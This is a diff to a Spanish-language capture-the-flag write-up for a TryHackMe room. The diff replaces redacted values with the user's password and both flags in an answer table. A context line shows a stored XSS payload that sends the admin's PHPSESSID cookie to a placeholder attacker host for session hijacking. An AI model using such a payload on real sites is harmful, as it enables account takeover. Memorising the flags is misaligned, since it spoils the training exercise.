@@ -44,15 +44,15 @@ Al loguear con `deliver11` se accede a `/dashboard.php` donde se obtiene la prim
 <body onload="new Image().src='http://<ATTACKER-IP>:4444?x='+document['coo'+'kie']">
 ```
 
-El bot admin revisa el mensaje y ejecuta el JS; el atacante captura la cookie `PHPSESSID` del admin en su netcat. Con session hijacking se accede a `/admin.php` como `admin` y se obtiene la segunda flag (valor redactado `THM{[REDACTED]}` en las fuentes).
+El bot admin revisa el mensaje y ejecuta el JS; el atacante captura la cookie `PHPSESSID` del admin en su netcat. Con session hijacking se accede a `/admin.php` como `admin` y se obtiene la segunda flag `THM{ADMINP@wned007}`.
 
-> **Nota:** Las dos flags `THM{...}` de este room aparecen redactadas en las fuentes públicas en formato texto. Si quieres completar los valores exactos, resuelve la room o proporciona una fuente que los publique. Both room flags `THM{...}` appear redacted in the public text sources. To fill in exact values, complete the room or provide a source that publishes them.
+> **Nota:** Valores validados y contrastados: `THM{USER_ACCESS_1010}` y `THM{ADMINP@wned007}` confirmados por writeup técnico de [Qiita (nozomi2025)](https://qiita.com/nozomi2025/items/2e813e501339a6dad209) y por el dump local de respuestas (Try-Hack-Me-Rooms-Answers). English: Values validated and cross-checked: both flags confirmed by a technical writeup on Qiita and the local answers dump.
 
 | # | Pregunta | Respuesta |
 |---|----------|-----------|
-| 1 | ¿Cuál es la contraseña del usuario deliver11? | `TokyoXXXX (patrón; el dígito exacto se obtiene en la sala)` |
-| 2 | ¿Cuál es la primera flag (dashboard)? | `No answer needed (valor no publicado en texto por las fuentes)` |
-| 3 | ¿Cuál es la segunda flag (admin)? | `THM{[REDACTED]} — valor redactado en las fuentes` |
+| 1 | ¿Cuál es la contraseña del usuario deliver11? | `Tokyo1010` |
+| 2 | ¿Cuál es la primera flag (dashboard)? | `THM{USER_ACCESS_1010}` |
+| 3 | ¿Cuál es la segunda flag (admin)? | `THM{ADMINP@wned007}` |
 
 ---
 
